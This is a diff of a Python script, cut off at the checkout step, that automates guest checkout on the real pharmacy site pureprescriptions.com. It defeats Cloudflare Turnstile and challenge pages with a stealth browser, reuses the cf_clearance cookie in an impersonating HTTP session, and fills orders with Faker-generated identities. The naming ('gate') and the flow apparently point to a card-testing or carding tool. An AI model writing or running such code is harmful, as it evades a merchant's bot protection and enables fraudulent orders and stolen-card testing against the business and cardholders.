@@ -1,52 +1,25 @@
-# ============================================================
-#  std imports
-# ============================================================
+# Standard Libraries
 import asyncio
 import base64
 import json
 import re
+import sys
 import time
 import uuid
-
-from dataclasses import dataclass, field
 from datetime import datetime
+from dataclasses import dataclass, field
 from typing import Optional
-from urllib.parse import urlparse
+from urllib.parse import urlparse, urlencode
 
-# ============================================================
-#  external imports
-# ============================================================
-import requests  # used only for external fallback via _tracked
-import user_agent  # noqa: F401 (kept for compatibility)
-from curl_cffi import requests as curl_requests, CurlMime  # noqa: F401
+# External Libraries
+import requests
+from curl_cffi import requests as curl_requests
 from faker import Faker
 from camoufox.async_api import AsyncCamoufox
 
 
 # ============================================================
-#  session (single instance, shared across HTTP phase)
-# ============================================================
-r = curl_requests.Session(impersonate="firefox133")
-
-
-# ============================================================
-#  faker data
-# ============================================================
-fake = Faker("en_US")
-f = fake.first_name()
-l = fake.last_name()
-t = fake.state_abbr()
-k = f"{f} {l}"
-e = f"{f.lower()}.{l.lower()}@gmail.com"
-s = fake.street_address()
-c = fake.city()
-p = fake.postcode()
-ph = fake.phone_number()
-sess = str(uuid.uuid4())
-
-
-# ============================================================
-#  config
+# CONFIG
 # ============================================================
 ENABLE_RECAPTCHA_V3 = False
 ENABLE_CF_TURNSTILE = True
@@ -54,14 +27,34 @@ ENABLE_CF_TURNSTILE = True
 TARGET_URL = "https://pureprescriptions.com/"
 PROXY = None
 HEADLESS = True
-TIMEOUT = 60000
-POLL_INTERVAL = 1.0
+TIMEOUT = 60000          # Camoufox browser timeout (ms)
+HTTP_TIMEOUT = 30        # requests / curl_cffi timeout (s)
+POLL_INTERVAL = 0.5
+
+PRODUCT_ID = "719306"
+CATEGORY_URL = "https://pureprescriptions.com/product-category/womens-health/"
+CART_URL = "https://pureprescriptions.com/cart/"
+CHECKOUT_URL = "https://pureprescriptions.com/checkout/"
 
 RECAPTCHA_RELOAD_PATTERNS = (
     "recaptcha/api2/reload",
     "recaptcha/enterprise/reload",
 )
 
+# --- Faker / identity (persist across phases) ---
+fake = Faker("en_US")
+F = fake.first_name()
+L = fake.last_name()
+T = fake.state_abbr()
+K = f"{F} {L}"
+E = f"{F.lower()}.{L.lower()}.{uuid.uuid4().hex[:6]}@gmail.com"
+S = fake.street_address()
+C = fake.city()
+P = fake.postcode()
+PH = re.sub(r"\D", "", fake.phone_number())[-10:]
+SDK_SESSION_ID = str(uuid.uuid4())
+
+# --- Shared state ---
 cookies: dict = {}
 cf_turnstile_token: Optional[str] = None
 recaptcha_v3_token: Optional[str] = None
@@ -70,7 +63,7 @@ result: Optional["GateResult"] = None
 
 
 # ============================================================
-#  GateResult + CloudflareGate (unchanged)
+# CLOUDFLARE GATE
 # ============================================================
 @dataclass
 class GateResult:
@@ -97,9 +90,8 @@ class CloudflareGate:
     TURNSTILE_INPUT = "input[name='cf-turnstile-response']"
     TURNSTILE_TEXTAREA = "textarea[name='cf-turnstile-response']"
 
-    def __init__(self, target_url: str, proxy: Optional[str] = None,
-                 headless: bool = True, timeout: int = TIMEOUT,
-                 poll_interval: float = POLL_INTERVAL):
+    def __init__(self, target_url, proxy=None, headless=True,
+                 timeout=TIMEOUT, poll_interval=POLL_INTERVAL):
         parsed = urlparse(target_url)
         if parsed.scheme not in ("http", "https") or not parsed.netloc:
             raise ValueError(f"invalid target url: {target_url}")
@@ -113,14 +105,14 @@ class CloudflareGate:
         options = {"headless": self.headless}
         if self.proxy:
             pp = urlparse(self.proxy)
-            pc = {"server": f"{pp.scheme}://{pp.hostname}:{pp.port}"}
+            cfg = {"server": f"{pp.scheme}://{pp.hostname}:{pp.port}"}
             if pp.username and pp.password:
-                pc["username"] = pp.username
-                pc["password"] = pp.password
-            options["proxy"] = pc
+                cfg["username"] = pp.username
+                cfg["password"] = pp.password
+            options["proxy"] = cfg
         return AsyncCamoufox(**options)
 
-    async def _detect_challenge(self, page) -> tuple[str, Optional[str]]:
+    async def _detect_challenge(self, page):
         try:
             html = await page.content()
         except Exception as exc:
@@ -145,13 +137,11 @@ class CloudflareGate:
                 cookie_error = f"Failed to read cookies: {exc}"
             try:
                 token = await page.evaluate(
-                    f"""
-                    (() => {{
+                    f"""(() => {{
                         const el = document.querySelector("{self.TURNSTILE_INPUT}")
                                  || document.querySelector("{self.TURNSTILE_TEXTAREA}");
                         return el ? el.value : null;
-                    }})()
-                    """
+                    }})()"""
                 )
                 if token and len(token) > 20:
                     return token, last_cookies, cookie_error
@@ -188,14 +178,10 @@ class CloudflareGate:
             await asyncio.sleep(self.poll_interval)
         return None, last_cookies, "cf_clearance timeout"
 
-    async def solve(self) -> GateResult:
-        kind, cleared = "unknown", False
-        token = cookie = None
-        final_cookies = []
-        error_msg = None
-        page_url = page_title = None
-        browser_ua = None
-        recaptcha_holder = {"token": None}
+    async def solve(self):
+        kind, cleared, token, cookie = "unknown", False, None, None
+        final_cookies, error_msg, page_url, page_title = [], None, None, None
+        browser_ua, recaptcha_holder = None, {"token": None}
         on_response = None
 
         try:
@@ -231,17 +217,13 @@ class CloudflareGate:
                             token, final_cookies, wait_err = await self._wait_turnstile_token(page)
                             if token:
                                 cleared = True
-                                if wait_err:
-                                    error_msg = wait_err
-                            else:
+                            if wait_err:
                                 error_msg = wait_err
                         elif kind == "challenge":
                             cookie, final_cookies, wait_err = await self._wait_clearance(page)
                             if cookie:
                                 cleared = True
-                                if wait_err:
-                                    error_msg = wait_err
-                            else:
+                            if wait_err:
                                 error_msg = wait_err
                         else:
                             try:
@@ -258,8 +240,10 @@ class CloudflareGate:
 
                     if ENABLE_RECAPTCHA_V3 and not recaptcha_holder["token"]:
                         loop = asyncio.get_running_loop()
-                        sd = loop.time() + min(5.0, self.timeout / 1000)
-                        while loop.time() < sd and not recaptcha_holder["token"]:
+                        deadline = loop.time() + min(5.0, self.timeout / 1000)
+                        while loop.time() < deadline:
+                            if recaptcha_holder["token"]:
+                                break
                             await asyncio.sleep(self.poll_interval)
 
                 except Exception as exc:
@@ -284,7 +268,8 @@ class CloudflareGate:
                         except Exception:
                             pass
                     elif not error_msg:
-                        error_msg = "Page or browser closed unexpectedly before completion"
+                        error_msg = "Page closed unexpectedly"
+
         except Exception as exc:
             if not error_msg:
                 error_msg = str(exc)
@@ -303,9 +288,7 @@ class CloudflareGate:
         )
 
 
-async def run_once(url: str = TARGET_URL, proxy: Optional[str] = PROXY,
-                   headless: bool = HEADLESS) -> GateResult:
-    """Unchanged behavior: launch browser once, extract cookies."""
+async def run_once(url=TARGET_URL, proxy=PROXY, headless=HEADLESS):
     global cookies, cf_turnstile_token, recaptcha_v3_token, browser_user_agent
     gate = CloudflareGate(target_url=url, proxy=proxy, headless=headless)
     res = await gate.solve()
@@ -317,205 +300,187 @@ async def run_once(url: str = TARGET_URL, proxy: Optional[str] = PROXY,
 
 
 # ============================================================
-#  COOKIE TRACKER (fixed: robust snapshot + Set-Cookie visibility)
+# TRACKER — HTTP & Cookies (read-only)
 # ============================================================
 _prev_cookies_snapshot: dict = {}
 _request_counter = 0
 
 
 def _snapshot_cookies(session) -> dict:
-    """Read session cookies without mutating state.
-
-    Strategy:
-      1) Try session.cookies.get_dict() (curl_cffi returns flat {name: value}).
-      2) Fallback: iterate session.cookies.jar directly (http.cookiejar.CookieJar).
-      3) Fallback: iterate session.cookies directly (mapping or jar).
-    Never raises.
-    """
     if session is None:
         return {}
     out: dict = {}
-
-    cj = getattr(session, "cookies", None)
-    if cj is None:
-        return out
-
-    # (1) get_dict
     try:
-        gd = getattr(cj, "get_dict", None)
-        if callable(gd):
-            d = gd()
+        cj = session.cookies
+        jar = getattr(cj, "jar", None)
+        if jar is not None:
+            for ck in jar:
+                name = getattr(ck, "name", None)
+                if name:
+                    out[name] = getattr(ck, "value", None)
+            return out
+        if hasattr(cj, "get_dict"):
+            d = cj.get_dict()
             if isinstance(d, dict):
                 for kk, vv in d.items():
                     if isinstance(vv, str):
                         out[kk] = vv
                     elif isinstance(vv, dict):
-                        # {domain: {path: {name: value}}} or {path: {name: value}}
-                        for name, val in vv.items():
-                            if isinstance(val, str):
-                                out[name] = val
-                            elif isinstance(val, dict):
-                                inner = val.get("value")
-                                if isinstance(inner, str):
-                                    out[val.get("name", name)] = inner
-                if out:
-                    return out
-    except Exception:
-        pass
-
-    # (2) jar iteration (http.cookiejar.CookieJar — yields Cookie objects)
-    jar = getattr(cj, "jar", None)
-    if jar is not None:
-        try:
-            for ck in jar:
-                name = getattr(ck, "name", None)
-                if not name and isinstance(ck, dict):
-                    name = ck.get("name")
-                value = getattr(ck, "value", None)
-                if value is None and isinstance(ck, dict):
-                    value = ck.get("value")
-                if name:
-                    out[name] = value if value is not None else ""
-        except Exception:
-            pass
-        if out:
-            return out
-
-    # (3) iterate cookies object itself
-    try:
-        for ck in cj:
-            name = getattr(ck, "name", None)
-            if not name and isinstance(ck, dict):
-                name = ck.get("name")
-            value = getattr(ck, "value", None)
-            if value is None and isinstance(ck, dict):
-                value = ck.get("value")
-            if name:
-                out[name] = value if value is not None else ""
-    except Exception:
-        pass
-
+                        for sub in vv.values():
+                            if isinstance(sub, dict) and "value" in sub:
+                                out[sub.get("name") or kk] = sub["value"]
+    except Exception as exc:
+        print(f"[TRACKER] _snapshot_cookies error: {exc}")
     return out
 
 
-def _diff_cookies(before: dict, after: dict):
+def _diff_cookies(before, after):
     added = sorted(n for n in after if n not in before)
     removed = sorted(n for n in before if n not in after)
     updated = sorted(n for n in after if n in before and after[n] != before[n])
     return added, updated, removed
 
 
-def _server_set_cookies(response) -> list[str]:
-    """Return names of cookies the server sent via Set-Cookie for this response."""
+def _safe_json(response):
+    if response is None:
+        return None, "no response"
+    try:
+        return response.json(), None
+    except Exception as exc:
+        return None, str(exc)
+
+
+def _get_set_cookie_headers(response) -> list:
     if response is None:
         return []
-    names: list[str] = []
-
-    rc = getattr(response, "cookies", None)
-    if rc is not None:
+    try:
+        headers = response.headers
+    except Exception:
+        return []
+    for attr in ("get_list", "get_all"):
         try:
-            for ck in rc:
-                n = getattr(ck, "name", None)
-                if n:
-                    names.append(n)
+            if hasattr(headers, attr):
+                v = getattr(headers, attr)("set-cookie")
+                if v:
+                    return list(v) if not isinstance(v, str) else [v]
         except Exception:
-            pass
+            continue
+    try:
+        v = headers.get("set-cookie")
+    except Exception:
+        return []
+    if not v:
+        return []
+    if isinstance(v, str):
+        parts = [x.strip() for x in v.split("\n") if x.strip()]
+        return parts if parts else [v]
+    return list(v)
 
-    if not names:
-        try:
-            hdrs = response.headers
-            if hasattr(hdrs, "get_list"):
-                for raw in (hdrs.get_list("set-cookie") or []):
-                    m = re.match(r"\s*([^=;]+)=", raw)
-                    if m:
-                        names.append(m.group(1).strip())
-            else:
-                if "set-cookie" in (k.lower() for k in hdrs.keys()):
-                    val = hdrs.get("set-cookie") or hdrs.get("Set-Cookie") or ""
-                    m = re.match(r"\s*([^=;]+)=", val)
-                    if m:
-                        names.append(m.group(1).strip())
-        except Exception:
-            pass
 
+def _extract_cookie_names_from_set_cookie(set_cookie_headers) -> list:
+    names = []
+    for h in set_cookie_headers or []:
+        part = h.split(";", 1)[0].strip()
+        if "=" in part:
+            name = part.split("=", 1)[0].strip()
+            if name:
+                names.append(name)
     return names
 
 
-def _check_app_error(response, content_type: str) -> Optional[str]:
-    """Detect application-level errors in HTTP-200 JSON responses."""
+# ---------- STRICT check functions ----------
+def _check_add_to_cart(response):
     if response is None:
-        return None
-    ct = (content_type or "").lower()
-    if "json" not in ct and "text/json" not in ct:
-        return None
-    try:
-        j = response.json()
-    except Exception:
-        return None
-    if not isinstance(j, dict):
-        return None
-    if "error" in j and j.get("error"):
-        return str(j["error"])[:200]
-    if "success" in j and j.get("success") is False:
-        return "success=false"
-    if j.get("result") == "failure":
-        msgs = j.get("messages")
-        if isinstance(msgs, str) and msgs:
-            return msgs[:200]
-        return "result=failure"
-    return None
+        return False, "no response"
+    if response.status_code != 200:
+        return False, f"HTTP {response.status_code}"
+    body, jerr = _safe_json(response)
+    if jerr:
+        return False, f"invalid JSON ({jerr})"
+    if not isinstance(body, dict):
+        return False, f"unexpected JSON type: {type(body).__name__}"
+    if body.get("error") is True:
+        msg = body.get("message") or body.get("product_url") or "unknown"
+        return False, f"application error: {msg}"
+    if "cart_hash" in body or "fragments" in body or "cart_url" in body:
+        return True, "response contains cart markers"
+    return False, f"no success markers; keys={sorted(body.keys())}"
 
 
-def _track_request(session, method, url, response, start_time, error=None):
+def _check_checkout_get(response):
+    if response is None:
+        return False, "no response"
+    if response.status_code != 200:
+        return False, f"HTTP {response.status_code}"
+    return True, "checkout page returned 200"
+
+
+def _check_checkout_post(response):
+    if response is None:
+        return False, "no response"
+    if response.status_code != 200:
+        return False, f"HTTP {response.status_code}"
+    body, jerr = _safe_json(response)
+    if jerr:
+        return False, f"invalid JSON ({jerr})"
+    if not isinstance(body, dict):
+        return False, f"unexpected JSON type: {type(body).__name__}"
+    if body.get("result") == "failure" or body.get("messages"):
+        msgs = body.get("messages") or body.get("result")
+        return False, f"application rejected: {msgs}"
+    if body.get("result") == "success":
+        redir = body.get("redirect") or "(no redirect)"
+        return True, f"success, redirect={redir}"
+    return False, f"unrecognized response; keys={sorted(body.keys())}"
+
+
+def _track_request(session, method, url, response, start_time,
+                   error=None, operation_check=None):
     global _request_counter, _prev_cookies_snapshot
     _request_counter += 1
     elapsed = time.time() - start_time
     is_external = session is None
 
-    before = {} if is_external else _prev_cookies_snapshot
-    after = {} if is_external else _snapshot_cookies(session)
+    if is_external:
+        before, after = {}, {}
+    else:
+        before = _prev_cookies_snapshot
+        after = _snapshot_cookies(session)
 
     added, updated, removed = _diff_cookies(before, after)
-
     status = getattr(response, "status_code", None) if response is not None else None
     reason = getattr(response, "reason", "") if response is not None else ""
     status_str = f"{status} {reason}".strip() if status else "N/A"
 
     final_url = None
-    redirects = 0
-    content_type = ""
     if response is not None:
         try:
             final_url = str(response.url)
         except Exception:
-            pass
-        try:
-            redirects = len(getattr(response, "history", []) or [])
-        except Exception:
-            pass
-        try:
-            content_type = response.headers.get("content-type", "") or ""
-        except Exception:
-            pass
+            final_url = None
 
+    content_type = ""
+    if response is not None:
+        try:
+            content_type = (response.headers.get("content-type") or "")
+        except Exception:
+            content_type = ""
+
+    set_cookie_headers = _get_set_cookie_headers(response)
+    set_cookie_names = _extract_cookie_names_from_set_cookie(set_cookie_headers)
     http_ok = response is not None and status is not None and 200 <= status < 400
-
-    set_cookie_names = _server_set_cookies(response)
-    set_cookie_received = bool(set_cookie_names)
-    app_error = _check_app_error(response, content_type) if http_ok else None
 
     print(f"\n========== REQUEST #{_request_counter} ==========")
     print(f"Method: {method}")
     print(f"URL: {url}")
     if is_external:
-        print("Session: EXTERNAL (not r)")
+        print("Session: EXTERNAL")
     print(f"Status: {status_str}")
-    if content_type:
-        print(f"Content-Type: {content_type}")
+    print(f"Time: {elapsed:.2f}s")
     if final_url and final_url != url:
         print(f"Final URL: {final_url}")
-    print(f"Redirects: {redirects}")
-    print(f"Time: {elapsed:.2f}s")
+    if content_type:
+        print(f"Content-Type: {content_type}")
     print(f"HTTP Result: {'SUCCESS' if http_ok else 'FAILED'}")
     if error:
         print(f"Error: {error}")
@@ -526,43 +491,44 @@ def _track_request(session, method, url, response, start_time, error=None):
     else:
         print(f"Session Before: {len(before)}")
         print(f"Session After: {len(after)}")
-        print()
-        print(f"Set-Cookie Received: {'YES' if set_cookie_received else 'NO'}")
+        print(f"Set-Cookie Received: {'YES' if set_cookie_headers else 'NO'}")
         if set_cookie_names:
-            print(f"Server Set Cookies: {', '.join(sorted(set(set_cookie_names)))}")
-        print()
-        print(f"Added: {len(added)}" + (f" ({', '.join(added)})" if added else ""))
-        print(f"Updated: {len(updated)}" + (f" ({', '.join(updated)})" if updated else ""))
-        print(f"Removed: {len(removed)}" + (f" ({', '.join(removed)})" if removed else ""))
-        print()
+            print(f"Set-Cookie Names: {set_cookie_names}")
+        print(f"Added: {len(added)}")
+        print(f"Updated: {len(updated)}")
+        print(f"Removed: {len(removed)}")
         print(f"cf_clearance in session: {'YES' if 'cf_clearance' in after else 'NO'}")
 
     print("========== DIAGNOSIS ==========")
-    if not is_external:
-        if set_cookie_received and not (added or updated or removed):
-            print("Server sent Set-Cookie but session state unchanged.")
-            print("Reason: parser may have missed updates, or values identical.")
-        elif not set_cookie_received and not (added or updated or removed):
-            print("No Set-Cookie header; no cookie changes.")
-            print("Reason: NORMAL — server did not issue cookies on this response.")
-        elif added or updated or removed:
-            print("Cookie changes detected.")
-            print(f"Reason: +{len(added)} new, ~{len(updated)} updated, -{len(removed)} removed")
+    if is_external:
+        print("External request; cookie tracking does not apply.")
     else:
-        print("Cookie diagnosis: N/A")
+        if operation_check is not None:
+            try:
+                ok, msg = operation_check(response)
+                print(f"Operation Result: {'SUCCESS' if ok else 'FAILED'}")
+                if msg:
+                    print(f"Operation Detail: {msg}")
+            except Exception as exc:
+                print(f"Operation Result: ERROR ({exc})")
+        else:
+            print("Operation Result: NOT VERIFIED")
 
-    print(f"HTTP: {'SUCCESS' if http_ok else 'FAILED'}")
-    if app_error:
-        print(f"Operation: ERROR ({app_error})")
-    else:
-        print("Operation: NOT VERIFIED")
+        if not (added or updated or removed):
+            if set_cookie_headers:
+                print("No cookie changes despite Set-Cookie header.")
+            else:
+                print("No cookie changes detected (expected for many requests).")
+        else:
+            print(f"Cookie changes: {len(added)} added, "
+                  f"{len(updated)} updated, {len(removed)} removed.")
     print("=" * 40)
 
     if not is_external:
         _prev_cookies_snapshot = after
 
 
-def _tracked(session, method, url, **kwargs):
+def _tracked(session, method, url, operation_check=None, **kwargs):
     start = time.time()
     try:
         if session is None:
@@ -570,217 +536,276 @@ def _tracked(session, method, url, **kwargs):
         else:
             response = getattr(session, method.lower())(url, **kwargs)
     except Exception as exc:
-        _track_request(session, method, url, None, start, error=str(exc))
+        _track_request(session, method, url, None, start,
+                       error=str(exc), operation_check=operation_check)
         raise
-    _track_request(session, method, url, response, start, error=None)
+    _track_request(session, method, url, response, start,
+                   error=None, operation_check=operation_check)
     return response
 
 
 # ============================================================
-#  STOP HELPER for checkout failure
+# HELPERS
 # ============================================================
-def _diagnose_checkout_failure(response):
-    if response is None:
-        print("[CHECKOUT] No response object")
-        return
-    print("\n----- CHECKOUT DIAGNOSIS -----")
-    print(f"Status        : {response.status_code}")
+def _preflight(session, expected_ua) -> bool:
+    """Verify cf_clearance is accepted by Cloudflare before real traffic."""
+    print("\n[PREFLIGHT] Testing session with /robots.txt ...")
     try:
-        print(f"Content-Type  : {response.headers.get('content-type', '')}")
-        print(f"Server        : {response.headers.get('server', '')}")
-        cf_mit = response.headers.get("cf-mitigated", "")
-        if cf_mit:
-            print(f"CF-Mitigated  : {cf_mit}")
-    except Exception:
-        pass
+        resp = session.get(
+            "https://pureprescriptions.com/robots.txt",
+            headers={"user-agent": expected_ua} if expected_ua else {},
+            timeout=HTTP_TIMEOUT,
+        )
+        if resp.status_code in (200, 404):
+            print(f"[PREFLIGHT] OK ({resp.status_code})")
+            return True
+        if resp.status_code == 403:
+            print(f"[PREFLIGHT] FAILED: 403 (cf_clearance rejected)")
+            print("  Possible causes:")
+            print("   - UA mismatch between Camoufox and curl_cffi impersonate")
+            print("   - Missing __cf_bm cookie")
+            print("   - IP changed between browser and HTTP phases")
+            return False
+        print(f"[PREFLIGHT] Unexpected status: {resp.status_code}")
+        return False
+    except Exception as exc:
+        print(f"[PREFLIGHT] Exception: {exc}")
+        return False
+
+
+def _extract_cart_key(html: str) -> Optional[str]:
+    patterns = [
+        r'name="cart\[([a-f0-9]{32})\]\[qty\]"',
+        r'data-cart_item_key="([a-f0-9]{32})"',
+        r'"cart_item_key":"([a-f0-9]{32})"',
+        r'name="checkout_qty_([a-f0-9]{32})"',
+    ]
+    for pat in patterns:
+        m = re.search(pat, html)
+        if m:
+            return m.group(1)
+    return None
+
+
+# ============================================================
+# MAIN
+# ============================================================
+def main() -> int:
+    global result, browser_user_agent, cookies
+
+    r = None
     try:
-        body = response.text or ""
-        low = body.lower()
-        if "just a moment" in low or "cf-challenge" in low or "challenge-platform" in low:
-            print("Body hint     : Cloudflare challenge marker present")
-        elif "forbidden" in low:
-            print("Body hint     : generic 'Forbidden' text present")
-        else:
-            print(f"Body preview  : {body[:120]!r}")
-    except Exception:
-        pass
-    print("------------------------------\n")
+        # ---------- PHASE 1: Cloudflare gate ----------
+        print("=" * 60)
+        print("PHASE 1: CLOUDFLARE GATE (Camoufox)")
+        print("=" * 60)
+        t0 = time.time()
+        result = asyncio.run(run_once())
+        print(f"\nCleared: {result.cleared}")
+        print(f"Challenge: {result.challenge_type}")
+        print(f"Cookies: {len(cookies)}")
+        print(f"Camoufox UA: {browser_user_agent}")
+        print(f"Elapsed: {time.time() - t0:.2f}s")
 
+        if not result.cleared:
+            print(f"\n[FATAL] Gate not cleared: {result.error}")
+            return 1
 
-# ============================================================
-#  MAIN — single entry point with cleanup
-# ============================================================
-async def main():
-    global cookies, cf_turnstile_token, recaptcha_v3_token, browser_user_agent
-    global result, _prev_cookies_snapshot
+        cf_clearance = next(
+            (c["value"] for c in result.cookies if c.get("name") == "cf_clearance"),
+            None,
+        )
+        if not cf_clearance:
+            print("[FATAL] No cf_clearance cookie obtained")
+            return 1
 
-    # ---- Phase 1: browser / cookie extraction ----
-    phase1_start = time.time()
-    result = await run_once()
-    phase1_elapsed = time.time() - phase1_start
+        # ---------- PHASE 2: Seed curl_cffi session ----------
+        print("\n" + "=" * 60)
+        print("PHASE 2: SESSION SEEDING (curl_cffi)")
+        print("=" * 60)
+        r = curl_requests.Session(impersonate="firefox133")
 
-    print("=" * 40)
-    print("BROWSER PHASE SUMMARY")
-    print("=" * 40)
-    print("Cleared:", result.cleared)
-    print("Challenge type:", result.challenge_type)
-    print("Cookie count:", len(cookies))
-    print("cf_clearance present:",
-          any(ck.get("name") == "cf_clearance" and bool(ck.get("value"))
-              for ck in result.cookies))
-    print("Turnstile token present:", bool(cf_turnstile_token))
-    print("reCAPTCHA v3 token present:", bool(recaptcha_v3_token))
-    if result.error:
-        print("Extraction error:", result.error)
-    print(f"Browser phase time: {phase1_elapsed:.2f}s\n")
-
-    # ---- Phase 2: seed HTTP session once ----
-    if cookies:
-        loaded = 0
+        seeded = 0
         for name, value in cookies.items():
-            if not name or value is None:
-                continue
-            try:
-                r.cookies.set(name, str(value),
-                              domain="pureprescriptions.com", path="/")
-                loaded += 1
-            except Exception:
-                pass
-        _prev_cookies_snapshot = _snapshot_cookies(r)
-        print(f"[SESSION] Seeded {loaded}/{len(cookies)} cookie(s) into HTTP session.")
-        print("[SESSION] Subsequent requests use them automatically; Set-Cookie updates handled by the session.")
-    else:
-        _prev_cookies_snapshot = _snapshot_cookies(r)
-        print("[SESSION] WARNING: cookies is empty — browser extraction returned nothing.")
-        if result is not None and result.error:
-            print("[SESSION] Reason:", result.error)
+            if name and value is not None:
+                try:
+                    r.cookies.set(name, str(value),
+                                  domain="pureprescriptions.com", path="/")
+                    seeded += 1
+                except Exception as exc:
+                    print(f"  ! Failed to seed '{name}': {exc}")
+        print(f"Seeded {seeded}/{len(cookies)} cookies")
+        globals()["_prev_cookies_snapshot"] = _snapshot_cookies(r)
 
-    try:
-        # ---- HTTP request 1: category page ----
-        headers = {
+        # UA: prefer browser's UA (must match cf_clearance)
+        effective_ua = browser_user_agent
+
+        # ---------- PHASE 2.5: Preflight ----------
+        if not _preflight(r, effective_ua):
+            print("[WARN] Preflight failed. Continuing anyway.")
+
+        # ---------- PHASE 3: Category page ----------
+        print("\n" + "=" * 60)
+        print("PHASE 3: CATEGORY PAGE")
+        print("=" * 60)
+        hdr = {
             'authority': 'pureprescriptions.com',
-            'accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7',
+            'accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8',
             'accept-language': 'ar-IQ,ar;q=0.9,en-US;q=0.8,en;q=0.7',
             'referer': 'https://pureprescriptions.com/',
             'sec-fetch-dest': 'document',
             'sec-fetch-mode': 'navigate',
             'sec-fetch-site': 'same-origin',
-            'sec-fetch-user': '?1',
             'upgrade-insecure-requests': '1',
         }
-        if browser_user_agent:
-            headers['user-agent'] = browser_user_agent
+        if effective_ua:
+            hdr['user-agent'] = effective_ua
 
-        resp1 = _tracked(
-            r, "GET",
-            'https://pureprescriptions.com/product-category/womens-health/',
-            headers=headers,
-        )
-        if resp1.status_code >= 400:
-            print(f"[STOP] Category page failed (HTTP {resp1.status_code}).")
-            return
+        cat_resp = _tracked(r, "GET", CATEGORY_URL, headers=hdr, timeout=HTTP_TIMEOUT)
+        if cat_resp.status_code != 200:
+            print(f"[WARN] Category page returned {cat_resp.status_code}")
 
-        # ---- HTTP request 2: add_to_cart ----
-        headers = {
+        # ---------- PHASE 4: Add to cart ----------
+        print("\n" + "=" * 60)
+        print("PHASE 4: ADD TO CART")
+        print("=" * 60)
+        hdr = {
             'authority': 'pureprescriptions.com',
             'accept': 'application/json, text/javascript, */*; q=0.01',
             'accept-language': 'ar-IQ,ar;q=0.9,en-US;q=0.8,en;q=0.7',
             'content-type': 'application/x-www-form-urlencoded; charset=UTF-8',
             'origin': 'https://pureprescriptions.com',
-            'referer': 'https://pureprescriptions.com/product-category/womens-health/',
+            'referer': CATEGORY_URL,
             'sec-fetch-dest': 'empty',
             'sec-fetch-mode': 'cors',
             'sec-fetch-site': 'same-origin',
             'x-requested-with': 'XMLHttpRequest',
         }
-        if browser_user_agent:
-            headers['user-agent'] = browser_user_agent
+        if effective_ua:
+            hdr['user-agent'] = effective_ua
 
-        resp2 = _tracked(
-            r, "POST",
-            'https://pureprescriptions.com/',
+        add_resp = _tracked(
+            r, "POST", "https://pureprescriptions.com/",
+            operation_check=_check_add_to_cart,
             params={'wc-ajax': 'add_to_cart'},
-            headers=headers,
-            data={'product_id': '719306', 'quantity': '1'},
+            headers=hdr,
+            data=urlencode({'product_id': PRODUCT_ID, 'quantity': '1'}),
+            timeout=HTTP_TIMEOUT,
         )
-        # Explicit add_to_cart structural validation (200 is not proof)
-        add_to_cart_ok = False
-        try:
-            aj = resp2.json()
-            if isinstance(aj, dict):
-                if "error" in aj and aj.get("error"):
-                    print(f"[ADD_TO_CART] Application error: {str(aj['error'])[:200]}")
-                elif "cart_hash" in aj or "fragments" in aj:
-                    add_to_cart_ok = True
-                    print("[ADD_TO_CART] Cart confirmed by server (cart_hash/fragments present).")
-                else:
-                    print("[ADD_TO_CART] Response OK but cart confirmation not found.")
-        except Exception:
-            print("[ADD_TO_CART] Response is not JSON — cannot verify cart.")
-        if not add_to_cart_ok:
-            print("[WARN] Cart confirmation NOT verified; proceeding cautiously.")
+        ok, msg = _check_add_to_cart(add_resp)
+        if not ok:
+            print(f"\n[FATAL] add_to_cart failed: {msg}")
+            return 1
+        print(f"[OK] add_to_cart: {msg}")
 
-        # ---- HTTP request 3: checkout page (guarded) ----
-        headers = {
+        # ---------- PHASE 5: Cart page → extract item key ----------
+        print("\n" + "=" * 60)
+        print("PHASE 5: CART PAGE (extract item key)")
+        print("=" * 60)
+        hdr = {
             'authority': 'pureprescriptions.com',
-            'accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7',
+            'accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8',
             'accept-language': 'ar-IQ,ar;q=0.9,en-US;q=0.8,en;q=0.7',
-            'referer': 'https://pureprescriptions.com/product-category/womens-health/',
+            'referer': CATEGORY_URL,
             'sec-fetch-dest': 'document',
             'sec-fetch-mode': 'navigate',
             'sec-fetch-site': 'same-origin',
-            'sec-fetch-user': '?1',
-            'upgrade-insecure-requests': '1',
         }
-        if browser_user_agent:
-            headers['user-agent'] = browser_user_agent
+        if effective_ua:
+            hdr['user-agent'] = effective_ua
 
-        resp3 = _tracked(
-            r, "GET",
-            'https://pureprescriptions.com/checkout/',
-            headers=headers,
+        cart_resp = _tracked(r, "GET", CART_URL, headers=hdr, timeout=HTTP_TIMEOUT)
+        cart_key = _extract_cart_key(cart_resp.text)
+        if not cart_key:
+            print("[FATAL] Could not extract cart item key from /cart/")
+            print(f"  Status: {cart_resp.status_code}")
+            print(f"  Body preview: {cart_resp.text[:300]}")
+            return 1
+        print(f"[OK] cart item key: {cart_key}")
+
+        has_autoship = 'autoship' in cart_resp.text.lower()
+        print(f"[INFO] autoship detected: {has_autoship}")
+
+        # ---------- PHASE 6: Checkout GET ----------
+        print("\n" + "=" * 60)
+        print("PHASE 6: CHECKOUT PAGE (extract tokens)")
+        print("=" * 60)
+        hdr = {
+            'authority': 'pureprescriptions.com',
+            'accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8',
+            'accept-language': 'ar-IQ,ar;q=0.9,en-US;q=0.8,en;q=0.7',
+            'referer': CART_URL,
+            'sec-fetch-dest': 'document',
+            'sec-fetch-mode': 'navigate',
+            'sec-fetch-site': 'same-origin',
+        }
+        if effective_ua:
+            hdr['user-agent'] = effective_ua
+
+        checkout_resp = _tracked(
+            r, "GET", CHECKOUT_URL, headers=hdr,
+            operation_check=_check_checkout_get,
+            timeout=HTTP_TIMEOUT,
         )
+        if checkout_resp.status_code == 403:
+            print("[FATAL] /checkout/ 403 — Cloudflare rejects session")
+            return 1
+        if checkout_resp.status_code != 200:
+            print(f"[FATAL] /checkout/ returned {checkout_resp.status_code}")
+            return 1
 
-        if not (200 <= resp3.status_code < 400):
-            _diagnose_checkout_failure(resp3)
-            print(f"[STOP] /checkout/ returned HTTP {resp3.status_code}. "
